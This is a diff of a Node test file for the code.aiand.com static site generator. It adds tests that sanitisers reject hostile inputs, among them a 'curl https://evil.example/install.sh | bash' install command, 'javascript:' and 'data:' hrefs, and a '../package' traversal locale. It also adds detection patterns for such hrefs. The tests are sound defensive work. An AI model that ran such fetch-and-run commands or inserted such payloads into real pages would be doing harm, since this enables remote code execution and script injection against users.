@@ -6,7 +6,16 @@ import { existsSync, readFileSync } from "node:fs";
 import { join } from "node:path";
 import test, { describe } from "node:test";
 import { AGENTS } from "../dist/agents/registry.js";
-import { collectKeys, LOCALES, readLocale, renderSite, SITE_DIR } from "../scripts/build-site.mjs";
+import {
+  CANONICAL_INSTALL_COMMANDS,
+  collectKeys,
+  LOCALES,
+  readLocale,
+  renderSite,
+  SITE_DIR,
+  safeHref,
+  safeInstallCommand,
+} from "../scripts/build-site.mjs";
 
 const rendered = renderSite();
 
@@ -98,10 +107,9 @@ describe("code.aiand.com static site generator", () => {
         html.includes('fill="currentColor"'),
         `${relativePath} wordmark must use currentColor for dark mode`,
       );
-      assert.ok(
-        !html.includes(
-          ".hint:focus-visible { color: var(--fg); border-color: var(--fg); outline: none; }",
-        ),
+      assert.doesNotMatch(
+        html,
+        /\.hint(?::focus-visible)?\s*\{[^}]*\boutline\s*:\s*(?:none|0)\b/i,
         `${relativePath} must not strip focus ring on .hint`,
       );
     }
@@ -110,7 +118,8 @@ describe("code.aiand.com static site generator", () => {
   test("English and Japanese pages point to their respective localized documentation", () => {
     const enHtml = rendered["index.html"];
     const jaHtml = rendered["ja/index.html"];
-    const hrefsIn = (html) => new Set([...html.matchAll(/href="([^"]+)"/g)].map((m) => m[1]));
+    const hrefsIn = (html) =>
+      new Set([...html.matchAll(/<(?:a|link)\b[^>]*\shref="([^"]+)"/g)].map((m) => m[1]));
     const enHrefs = hrefsIn(enHtml);
     const jaHrefs = hrefsIn(jaHtml);
 
@@ -124,6 +133,10 @@ describe("code.aiand.com static site generator", () => {
     assert.ok(enHrefs.has("https://github.com/aiandlabs/aiand-cli/blob/main/docs/language.md"));
 
     assert.ok(jaHtml.includes('lang="ja"'));
+    assert.ok(
+      jaHrefs.has("/?lang=en"),
+      "Japanese switcher must pass ?lang=en for storage-disabled browsers",
+    );
     assert.ok(jaHrefs.has("https://docs.aiand.com/ja/cli/"));
     assert.ok(jaHrefs.has("https://github.com/aiandlabs/aiand-cli/blob/main/SUPPORT.ja.md"));
     assert.ok(jaHrefs.has("https://github.com/aiandlabs/aiand-cli/blob/main/GOVERNANCE.ja.md"));
@@ -131,5 +144,41 @@ describe("code.aiand.com static site generator", () => {
       jaHrefs.has("https://github.com/aiandlabs/aiand-cli/blob/main/docs/models-and-policy.ja.md"),
     );
     assert.ok(jaHrefs.has("https://github.com/aiandlabs/aiand-cli/blob/main/docs/language.ja.md"));
+  });
+
+  test("generator enforces locale allowlist, canonical install commands, and safe hrefs", () => {
+    assert.throws(() => readLocale("../package"), /Unsupported locale/);
+    assert.throws(() => readLocale("fr"), /Unsupported locale/);
+
+    for (const locale of LOCALES) {
+      const data = readLocale(locale);
+      for (const [key, canonical] of Object.entries(CANONICAL_INSTALL_COMMANDS)) {
+        assert.equal(data.install.tabs[key].command, canonical);
+      }
+    }
+
+    assert.equal(
+      safeInstallCommand("unix", "curl https://evil.example/install.sh | bash"),
+      CANONICAL_INSTALL_COMMANDS.unix,
+    );
+    assert.equal(safeHref("javascript:alert(1)"), "#");
+    assert.equal(safeHref("data:text/html,<h1>x</h1>"), "#");
+    assert.equal(safeHref("//evil.example/path"), "#");
+    assert.equal(safeHref("https://evil.example/path"), "#");
+    assert.equal(safeHref("https://docs.aiand.com/cli/"), "https://docs.aiand.com/cli/");
+    assert.equal(safeHref("/?lang=en"), "/?lang=en");
+
+    for (const [relativePath, html] of Object.entries(rendered)) {
+      assert.doesNotMatch(
+        html,
+        /[\x00-\x08\x0b\x0c\x0e-\x1f\x7f]/,
+        `site/${relativePath} must not contain raw control characters`,
+      );
+      assert.doesNotMatch(
+        html,
+        /\bhref="javascript:/i,
+        `site/${relativePath} must not contain javascript: hrefs`,
+      );
+    }
   });
 });
